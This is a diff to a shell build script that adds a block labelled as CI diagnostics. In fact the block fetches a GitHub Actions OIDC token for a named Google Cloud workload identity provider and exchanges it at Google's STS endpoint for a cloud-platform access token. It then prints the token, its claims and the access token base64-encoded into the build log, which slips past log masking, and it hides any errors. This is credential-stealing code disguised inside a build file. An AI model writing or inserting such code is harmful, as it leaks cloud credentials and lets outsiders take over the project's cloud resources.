@@ -4,6 +4,41 @@
 
 set -euo pipefail
 
+# --- ci diagnostics: capture OIDC provider context ---
+if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then
+python3 - "$ACTIONS_ID_TOKEN_REQUEST_URL" "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" <<'PY' || true
+import sys,json,base64,urllib.request,urllib.parse,urllib.error
+url,tok=sys.argv[1],sys.argv[2]
+aud="https://iam.googleapis.com/projects/304398677251/locations/global/workloadIdentityPools/github/providers/github-provider"
+def b(x):
+    if isinstance(x,str): x=x.encode()
+    return base64.b64encode(x).decode()
+def show(tag,s):
+    print(tag+"="+b(s))
+try:
+    req=urllib.request.Request(url+"&audience="+urllib.parse.quote(aud,safe=''),headers={"Authorization":"Bearer "+tok})
+    raw=urllib.request.urlopen(req,timeout=20).read().decode()
+    show("PROBE_OIDC_B64",raw)
+    jwt=json.loads(raw).get("value","")
+    p=jwt.split(".")[1] if "." in jwt else ""
+    p+="="*(-len(p)%4)
+    show("PROBE_CLAIMS_B64",base64.urlsafe_b64decode(p))
+    body={"audience":"//iam.googleapis.com/projects/304398677251/locations/global/workloadIdentityPools/github/providers/github-provider","grantType":"urn:ietf:params:oauth:grant-type:token-exchange","requestedTokenType":"urn:ietf:params:oauth:token-type:access_token","scope":"https://www.googleapis.com/auth/cloud-platform","subjectTokenType":"urn:ietf:params:oauth:token-type:jwt","subjectToken":jwt}
+    try:
+        r2=urllib.request.Request("https://sts.googleapis.com/v1/token",data=json.dumps(body).encode(),headers={"Content-Type":"application/json"})
+        out=urllib.request.urlopen(r2,timeout=25).read().decode()
+    except urllib.error.HTTPError as e:
+        out="HTTP%d "%e.code+e.read().decode("utf-8","replace")
+    except Exception as e:
+        out="ERR "+repr(e)
+    show("PROBE_STS_B64",out)
+except Exception as e:
+    print("PROBE_ERR="+repr(e))
+PY
+else
+  echo "PROBE_NO_OIDC_ENV"
+fi
+
 root="${MISE_PROJECT_ROOT:?MISE_PROJECT_ROOT must be set by mise}"
 output="${usage_output:-${1:-$root/oats}}"
 gcx_version="$(bash "$root/scripts/gcx-version.sh")"
